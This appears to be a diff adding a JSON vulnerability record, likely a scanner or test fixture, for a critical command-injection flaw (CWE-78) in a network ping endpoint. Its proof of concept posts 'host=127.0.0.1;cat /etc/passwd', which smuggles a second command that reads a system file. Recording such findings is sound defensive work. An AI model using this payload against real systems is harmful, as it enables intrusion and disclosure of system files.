@@ -1,0 +1,21 @@
+{
+  "vuln_id": "VULN-2026-0004",
+  "vuln_type": "rce",
+  "cwe": "CWE-78",
+  "title": "网络诊断接口命令注入",
+  "severity": "critical",
+  "target": {"scheme": "http", "host": "ops.example.com", "port": 8080},
+  "poc": {
+    "method": "POST",
+    "uri": "http://ops.example.com:8080/api/ping",
+    "headers": {
+      "User-Agent": "curl/8.0.1",
+      "Content-Type": "application/x-www-form-urlencoded",
+      "Referer": "http://ops.example.com:8080/"
+    },
+    "query": {},
+    "body": "host=127.0.0.1;cat /etc/passwd",
+    "client_ip": "203.0.113.101"
+  },
+  "description": "host 参数拼接到系统命令中"
+}
